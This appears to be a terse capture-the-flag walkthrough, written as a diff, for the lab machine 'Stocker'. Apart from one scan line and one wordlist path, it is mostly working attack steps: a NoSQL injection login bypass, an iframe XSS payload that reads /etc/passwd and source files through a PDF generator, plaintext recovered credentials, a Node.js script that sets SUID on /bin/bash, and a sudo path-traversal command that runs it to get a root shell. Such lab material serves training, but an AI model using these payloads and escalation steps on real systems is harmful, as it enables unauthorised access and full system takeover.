@@ -1,0 +1,32 @@
+$ nmap -sC -sV -Pn-p- 10.10.11.196
+→ stocker.htb
+
+$ usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+→ dev.stocker.htb
+NoSQl Injection: {"username": {"$ne": null}, "password": {"$ne": null}}
+/api/order/{orderid}
+PDF maker: /api/po/{orderid}
+→ XSS in "title"
+XSS-Payload: <iframe src=file:///etc/passwd height=1000px width=1000px></iframe>
+<iframe src=file:///var/www/dev/index.js height=1000px width=1000px></iframe>
+
+user: angoose
+pass: IHeardPassphrasesArePrettySecure
+
+exploit.js:
+const { exec } = require("child_process");
+
+exec("chmod u+s /bin/bash", (error, stdout, stderr) => {
+    if (error) {
+        console.log(`error: ${error.message}`);
+        return;
+    }
+    if (stderr) {
+        console.log(`stderr: ${stderr}`);
+        return;
+    }
+    console.log(`stdout: ${stdout}`);
+});
+
+angoose$ sudo /usr/bin/node /usr/local/scripts/../../../../../../tmp/exploit.js
+angoose$ /usr/bin/bash -p
